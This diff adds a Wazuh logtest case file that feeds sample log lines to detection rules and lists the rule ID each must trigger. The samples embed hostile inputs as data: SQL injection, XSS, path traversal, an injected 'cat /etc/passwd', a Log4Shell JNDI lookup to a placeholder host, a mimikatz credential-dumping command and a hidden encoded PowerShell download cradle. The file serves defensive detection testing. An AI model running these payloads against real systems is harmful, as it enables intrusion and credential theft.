@@ -1,0 +1,214 @@
+# ------------------------------------------------------------------
+#  Wazuh logtest cases - wazuh-siem-hardening
+#
+#  How to run one case manually:
+#     sudo /var/ossec/bin/wazuh-logtest
+#     (paste the LOG line, press Enter twice)
+#
+#  Or non-interactively:
+#     printf '%s\n' "LOG LINE" | sudo /var/ossec/bin/wazuh-logtest
+#
+#  The expected rule id is what wazuh-logtest must report in Phase 3.
+#  Cases marked "windows" only match on a Windows agent (eventchannel
+#  decoder), so run those on the agent, not on the manager.
+#
+#  NOTE: correlation rules (frequency/timeframe) need real traffic;
+#  a single log line will only ever match the base rule listed here.
+# ------------------------------------------------------------------
+
+CASE 1 - SSH authentication failure (built-in rule)
+EXPECT 5710
+LOG Jan  1 00:00:00 testhost sshd[1234]: Failed password for invalid user admin from 203.0.113.5 port 4444 ssh2
+
+CASE 2 - SSH brute force / repeated failures (local rule 100100)
+EXPECT 100100
+NOTE Needs 6 failures from the same source within 120s, so feed this line 6 times.
+LOG Jan  1 00:00:00 testhost sshd[1234]: Failed password for root from 203.0.113.5 port 4444 ssh2
+
+CASE 3 - SQL injection in Apache access log
+EXPECT 100400
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET /index.php?id=1%20UNION%20SELECT%20password%20FROM%20users HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+
+CASE 4 - Cross-site scripting (XSS)
+EXPECT 100401
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET /search?q=<script>alert(1)</script> HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+
+CASE 5 - Path traversal / LFI
+EXPECT 100402
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+
+CASE 6 - Command injection
+EXPECT 100403
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+
+CASE 7 - Known attack scanner user-agent
+EXPECT 100406
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET / HTTP/1.1" 200 512 "-" "sqlmap/1.7.2#stable (https://sqlmap.org)"
+
+CASE 8 - nftables inbound drop (custom decoder + rule)
+EXPECT 100650
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=203.0.113.9 DST=192.0.2.55 LEN=60 PROTO=TCP SPT=5555 DPT=22
+
+CASE 9 - nftables forwarded (router mode) drop
+EXPECT 100653
+LOG Jan  1 00:00:00 testhost kernel: NFT-FWD-DROP: IN=eth0 OUT=eth1 MAC=00:11:22:33:44:55 SRC=203.0.113.9 DST=198.51.100.7 LEN=60 PROTO=TCP SPT=5555 DPT=445
+
+CASE 10 - Suricata malware / C2 alert (eve.json)
+EXPECT 100601
+LOG {"timestamp":"2026-01-01T00:00:00.000000+0000","event_type":"alert","src_ip":"203.0.113.7","src_port":5555,"dest_ip":"192.0.2.100","dest_port":80,"proto":"TCP","alert":{"action":"allowed","gid":1,"signature_id":2000001,"rev":1,"signature":"ET MALWARE Test Beacon","category":"A Network Trojan was detected","severity":1}}
+
+CASE 11 - Suricata exploit / privilege gain alert
+EXPECT 100602
+LOG {"timestamp":"2026-01-01T00:00:00.000000+0000","event_type":"alert","src_ip":"203.0.113.7","src_port":5555,"dest_ip":"192.0.2.100","dest_port":443,"proto":"TCP","alert":{"action":"allowed","gid":1,"signature_id":2010935,"rev":3,"signature":"ET EXPLOIT Possible Apache Struts RCE","category":"Attempted Administrator Privilege Gain","severity":1}}
+
+CASE 12 - Suricata scan / reconnaissance alert
+EXPECT 100606
+LOG {"timestamp":"2026-01-01T00:00:00.000000+0000","event_type":"alert","src_ip":"203.0.113.7","src_port":5555,"dest_ip":"192.0.2.100","dest_port":80,"proto":"TCP","alert":{"action":"allowed","gid":1,"signature_id":2000537,"rev":1,"signature":"ET SCAN Potential SSH Scan","category":"Network Scan","severity":2}}
+
+CASE 13 - Suricata IPS drop event
+EXPECT 100630
+LOG {"timestamp":"2026-01-01T00:00:00.000000+0000","event_type":"drop","src_ip":"203.0.113.7","src_port":5555,"dest_ip":"192.0.2.100","dest_port":80,"proto":"TCP","alert":{"action":"blocked","gid":1,"signature_id":2000001,"rev":1,"signature":"ET MALWARE Test Beacon","category":"A Network Trojan was detected","severity":1}}
+
+# FIM rules (100200-100216) cannot be triggered with wazuh-logtest text
+# lines: they are generated internally by wazuh-syscheckd (parent rules
+# 550/553/554). Test them for real instead (any of these is safe):
+#   sudo touch /etc/wazuh-fim-test.conf            -> FIM "added" (554)
+#   sudo sh -c 'echo test >> /etc/wazuh-fim-test.conf' -> FIM "modified" (550)
+#   sudo rm -f /etc/wazuh-fim-test.conf            -> FIM "deleted" (553)
+# A custom 100xxx rule only fires if the path matches its regex and its
+# extra conditions hold (e.g. 100215 only fires between 22:00 and 05:59).
+# Check the result in the Alerts tab or /var/ossec/logs/alerts/alerts.json.
+
+CASE 15 - Windows Sysmon credential dumping (agent-side only)
+EXPECT 100701
+NOTE Run with wazuh-logtest on the Windows agent, not on the manager.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Sysmon","eventID":"1","computer":"WIN-CLIENT"},"eventdata":{"image":"C:\\Tools\\mimikatz.exe","commandLine":"mimikatz.exe sekurlsa::logonpasswords","parentImage":"C:\\Windows\\System32\\cmd.exe"}}}
+
+CASE 16 - Windows Sysmon encoded PowerShell (agent-side only)
+EXPECT 100702
+NOTE Run with wazuh-logtest on the Windows agent, not on the manager.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Sysmon","eventID":"1","computer":"WIN-CLIENT"},"eventdata":{"image":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","commandLine":"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA","parentImage":"C:\\Windows\\System32\\cmd.exe"}}}
+
+# ==================================================================
+#  Threat intelligence, Zeek, DNS security and TPM cases
+#  (the demo IOCs in conf/lists are RFC5737 / example domains)
+# ==================================================================
+
+CASE 17 - Firewall drop from a threat-intel malicious IP
+EXPECT 100904
+NOTE Requires the installed CDB list malicious-ip (203.0.113.66 demo entry).
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=203.0.113.66 DST=192.0.2.55 LEN=60 PROTO=TCP SPT=5555 DPT=22
+
+CASE 18 - Zeek DNS query with a very long name (tunneling signal)
+EXPECT 101011
+LOG {"_path":"dns","ts":"2026-01-01T00:00:00Z","id.orig_h":"192.0.2.50","id.resp_h":"192.0.2.100","query":"this-is-a-very-long-dns-query-name.example.com","qtype_name":"A","rcode":"NOERROR"}
+
+CASE 19 - Zeek high-entropy DNS label (DGA)
+EXPECT 101012
+LOG {"_path":"dns","ts":"2026-01-01T00:00:00Z","id.orig_h":"192.0.2.50","id.resp_h":"192.0.2.100","query":"a1b2c3d4e5f6g7h8i9j0k1l2m3n4.example.com","qtype_name":"A","rcode":"NOERROR"}
+
+CASE 20 - Zeek HTTP SQL injection
+EXPECT 101022
+LOG {"_path":"http","ts":"2026-01-01T00:00:00Z","id.orig_h":"203.0.113.5","id.resp_h":"192.0.2.100","method":"GET","host":"lab.local","uri":"/index.php?id=1%20UNION%20SELECT%20password%20FROM%20users","status_code":200}
+
+CASE 21 - Zeek attack-tool user agent
+EXPECT 101021
+LOG {"_path":"http","ts":"2026-01-01T00:00:00Z","id.orig_h":"203.0.113.5","id.resp_h":"192.0.2.100","method":"GET","host":"lab.local","uri":"/","status_code":200,"user_agent":"sqlmap/1.7.2#stable"}
+
+CASE 22 - Zeek executable file transfer
+EXPECT 101041
+LOG {"_path":"files","ts":"2026-01-01T00:00:00Z","id.orig_h":"192.0.2.50","id.resp_h":"203.0.113.7","filename":"update.exe","mime_type":"application/x-dosexec"}
+
+CASE 23 - dnsmasq sinkhole blocked a malicious domain
+EXPECT 101301
+LOG Jan  1 00:00:00 testhost dnsmasq[1234]: config malware.example.com is 0.0.0.0
+
+CASE 24 - TPM PCR measurements changed since the baseline
+EXPECT 101401
+LOG {"event":"tpm_attest","host":"pc1","tpm":{"status":"changed","present":true,"ready":true,"secure_boot":true,"pcr_hash":"abc","baseline_hash":"def"}}
+
+CASE 25 - TPM Secure Boot disabled
+EXPECT 101402
+LOG {"event":"tpm_attest","host":"pc1","tpm":{"status":"ok","present":true,"ready":true,"secure_boot":false,"pcr_hash":"abc","baseline_hash":"abc"}}
+
+CASE 26 - Threat-intel malicious domain seen by Zeek DNS
+EXPECT 100920
+NOTE Requires the installed CDB list malicious-domain (c2.example.net demo entry).
+LOG {"_path":"dns","ts":"2026-01-01T00:00:00Z","id.orig_h":"192.0.2.50","id.resp_h":"192.0.2.100","query":"c2.example.net","qtype_name":"A","rcode":"NOERROR"}
+
+CASE 27 - Windows Kerberoasting (agent-side only)
+EXPECT 101100
+NOTE Run with wazuh-logtest on the Windows agent.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Security-Auditing","eventID":"4769","computer":"ad-dc-01"},"eventdata":{"targetUserName":"svc_sql","serviceName":"MSSQLSvc/db01","ticketEncryptionType":"0x17","ipAddress":"192.0.2.60"}}}
+
+CASE 28 - Windows event log cleared (agent-side only)
+EXPECT 101109
+NOTE Run with wazuh-logtest on the Windows agent.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Eventlog","eventID":"1102","computer":"ad-dc-01"},"eventdata":{"subjectUserName":"Administrator"}}}
+
+# ==================================================================
+#  Asset defense: AD, Apache/WAF, authorised red team
+#  (rule file 101600-asset-defense.xml)
+# ==================================================================
+
+CASE 29 - WAF blocked a request (ModSecurity denials)
+EXPECT 101640
+LOG Jan  1 00:00:00 web01 apache2: [client 203.0.113.5:5555] ModSecurity: Access denied with code 403 (phase 2) [id "949110"] [msg "Inbound Anomaly Score Exceeded"]
+
+CASE 30 - WAF CRS rule triggered (warning only)
+EXPECT 101641
+LOG Jan  1 00:00:00 web01 apache2: [client 203.0.113.5:5555] ModSecurity: Warning. Pattern match "union" [id "942100"] [msg "SQL Injection"]
+
+CASE 31 - Log4Shell attempt in the request path
+EXPECT 101649
+LOG 203.0.113.5 - - [01/Jan/2026:00:00:00 +0000] "GET /${jndi:ldap://203.0.113.7/a} HTTP/1.1" 404 512 "-" "Mozilla/5.0"
+
+CASE 32 - Webshell: web user spawned a shell (auditd)
+EXPECT 101647
+NOTE Needs auditd on the web server (see agents/harden-apache.sh).
+LOG type=SYSCALL msg=audit(1767225600.000:123): arch=c000003e syscall=59 success=yes exit=0 uid=33 gid=33 euid=33 comm="bash" exe="/usr/bin/bash" key="aegis_webroot"
+
+CASE 33 - Firewall drop targeting a critical asset
+EXPECT 101672
+NOTE Requires the installed CDB list critical-assets (192.0.2.50 entry).
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=198.51.100.9 DST=192.0.2.50 LEN=60 PROTO=TCP SPT=5555 DPT=80
+
+CASE 34 - Red-team scan labelling (authorised red-team host)
+EXPECT 101660
+NOTE Requires the installed CDB list red-team-ip (192.0.2.70 entry).
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=192.0.2.70 DST=192.0.2.200 LEN=60 PROTO=TCP SPT=5555 DPT=445
+
+# ==================================================================
+#  New coverage: ICMP/network DoS (101700) and remote execution (101800)
+# ==================================================================
+
+CASE 35 - ICMP error dropped by firewall (new rule 101700)
+EXPECT 101700
+NOTE Needs an nftables rule that logs drops with prefix "NFT-DROP". TYPE=8 is handled by the more specific child rule 101703.
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=203.0.113.9 DST=192.0.2.55 LEN=60 PROTO=ICMP TYPE=11
+
+CASE 36 - Zeek ICMP echo request (new rule 101706)
+EXPECT 101706
+NOTE Needs a Zeek build that writes icmp.log as JSON. Zeek 9 does not ship one; the production path on this manager is NFT-ICMP / rule 101707.
+LOG {"_path":"icmp","ts":"2026-01-01T00:00:00Z","id.orig_h":"203.0.113.9","id.resp_h":"192.0.2.55","type":8,"code":0}
+
+CASE 37 - Successful RDP logon from external address (new rule 101801)
+EXPECT 101801
+NOTE Run with wazuh-logtest on the Windows agent. Private source ranges are deliberately excluded.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Security-Auditing","eventID":"4624","computer":"WEB01"},"eventdata":{"targetUserName":"administrator","ipAddress":"203.0.113.44","logonType":"10"}}}
+
+CASE 38 - WMI remote process creation (new rule 101803)
+EXPECT 101803
+NOTE Run with wazuh-logtest on a Windows agent with Sysmon process creation (eventID 1) enabled.
+LOG {"win":{"system":{"providerName":"Microsoft-Windows-Sysmon","eventID":"1","computer":"WEB01"},"eventdata":{"parentImage":"C:\\Windows\\System32\\wbem\\wmiprvse.exe","image":"C:\\Windows\\System32\\cmd.exe","commandLine":"cmd.exe /c whoami"}}}
+
+CASE 39 - Allowed ICMP echo request logged by nftables (new rule 101707)
+EXPECT 101707
+NOTE Requires the NFT-ICMP log prefix added to the input chain. This is what makes a plain `ping -t` visible.
+LOG Jan  1 00:00:00 testhost kernel: [12345.678901] NFT-ICMP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=192.0.2.3 DST=192.0.2.100 LEN=60 PROTO=ICMP TYPE=8
+
+CASE 40 - ICMP echo request dropped by firewall (new rule 101703)
+EXPECT 101703
+NOTE More specific child of 101700; TYPE=8 wins over the generic drop rule.
+LOG Jan  1 00:00:00 testhost kernel: NFT-DROP: IN=eth0 OUT= MAC=00:11:22:33:44:55 SRC=203.0.113.9 DST=192.0.2.55 LEN=60 PROTO=ICMP TYPE=8
+
